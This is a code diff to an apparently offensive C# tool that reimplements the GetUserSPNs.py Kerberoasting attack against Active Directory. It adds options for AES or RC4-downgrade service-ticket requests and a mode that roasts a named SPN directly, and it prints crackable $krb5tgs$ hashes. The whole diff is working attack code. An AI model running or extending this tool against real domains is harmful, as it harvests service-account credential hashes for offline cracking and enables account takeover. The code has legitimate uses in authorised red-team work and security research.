@@ -2605,21 +2605,62 @@ switch (args[0])
         // GetUserSPNs.py (Kerberoasting): LDAP-search for accounts with a servicePrincipalName,
         // then request a service ticket (TGS) for each SPN using our TGT. The service ticket's
         // enc-part is encrypted with the service account's key -> a crackable $krb5tgs$ hash.
-        const string guUsage = "usage: get-userspns <domain-fqdn/user[:password]@host> [target-user] [port]";
+        const string guUsage = "usage: get-userspns <domain-fqdn/user[:password]@host> [target-user] [aes] [port]\n  'aes' requests AES-256 service tickets ($krb5tgs$18) instead of the default RC4 ($krb5tgs$23) downgrade";
         Creds _c = Creds.ResolveOrExit(args, 1, guUsage);
         string host = _c.Host, user = _c.User, password = _c.PasswordOrEmpty, domainFqdn = _c.DomainOrEmpty;
         if (string.IsNullOrEmpty(domainFqdn)) { Console.Error.WriteLine(guUsage); return 2; }
         string? targetUser = null;
         int ldapPort = 389;
+        int roastEtype = Krb5Constants.Rc4Hmac; // classic Kerberoast default (hashcat 13100)
         foreach (string a in args.Skip(_c.NextIndex))
         {
             if (int.TryParse(a, out int p)) ldapPort = p;
+            else if (a.Equals("aes", StringComparison.OrdinalIgnoreCase)) roastEtype = Krb5Constants.Aes256CtsHmacSha1;
+            else if (a.Equals("aes128", StringComparison.OrdinalIgnoreCase)) roastEtype = Krb5Constants.Aes128CtsHmacSha1;
             else targetUser = a;
         }
 
         string realm = domainFqdn.ToUpperInvariant();
         string baseDn = "dc=" + domainFqdn.Replace(".", ",dc=");
         string bindName = user.Contains('@') ? user : $"{user}@{domainFqdn}";
+        // Labels the etype we REQUEST in the TGS req-body; the ticket's actual etype (shown in the
+        // $krb5tgs$<etype>$ hash) is the service account's key etype and can differ (an AES-only
+        // account yields $krb5tgs$18 even under the RC4 downgrade request).
+        string etypeLabel = roastEtype switch
+        {
+            Krb5Constants.Aes256CtsHmacSha1 => "requesting AES-256 (etype 18)",
+            Krb5Constants.Aes128CtsHmacSha1 => "requesting AES-128 (etype 17)",
+            _ => "requesting RC4 (etype 23 downgrade)",
+        };
+
+        // Explicit-SPN mode: when the target token is itself an SPN (contains '/'), roast it directly
+        // without LDAP discovery — useful on hosts where the roastable account isn't an objectCategory
+        // person (e.g. a machine/krbtgt SPN) or when the SPN is already known.
+        if (targetUser is not null && targetUser.Contains('/'))
+        {
+            Tgt directTgt;
+            try
+            {
+                directTgt = KerberosClient.GetTgt(host, realm, user, password);
+            }
+            catch (Exception ex) when (ex is InvalidOperationException or InvalidDataException)
+            {
+                Console.Error.WriteLine($"[-] Could not get a TGT: {ex.Message}");
+                return 1;
+            }
+
+            Console.WriteLine($"Roasting SPN {targetUser} via KDC {host}:88 (GetUserSPNs.py, {etypeLabel})");
+            try
+            {
+                Console.WriteLine(KerberosClient.Kerberoast(host, directTgt, targetUser, targetUser, serviceEtype: roastEtype));
+                return 0;
+            }
+            catch (Exception ex) when (ex is InvalidOperationException or InvalidDataException)
+            {
+                Console.Error.WriteLine($"[-] {targetUser}: {ex.Message}");
+                return 1;
+            }
+        }
 
         // 1. LDAP-discover SPN accounts (enabled users with a servicePrincipalName).
         const int UF_ACCOUNTDISABLE = 0x000002;
@@ -2644,7 +2685,7 @@ switch (args[0])
         IReadOnlyList<SearchEntry> entries = ldap.Search(baseDn, LdapFilter.AllOf(conj.ToArray()),
             new[] { "servicePrincipalName", "sAMAccountName" }, pageSize: 1000);
 
-        Console.WriteLine($"Querying {host} ({baseDn}) for accounts with an SPN (GetUserSPNs.py)");
+        Console.WriteLine($"Querying {host} ({baseDn}) for accounts with an SPN (GetUserSPNs.py, {etypeLabel})");
         Console.WriteLine();
         if (entries.Count == 0)
         {
@@ -2681,7 +2722,7 @@ switch (args[0])
                     string spn = System.Text.Encoding.UTF8.GetString(v);
                     try
                     {
-                        Console.WriteLine(KerberosClient.Kerberoast(host, tgt, spn, sam));
+                        Console.WriteLine(KerberosClient.Kerberoast(host, tgt, spn, sam, serviceEtype: roastEtype));
                         roasted++;
                     }
                     catch (Exception ex) when (ex is InvalidOperationException or InvalidDataException)
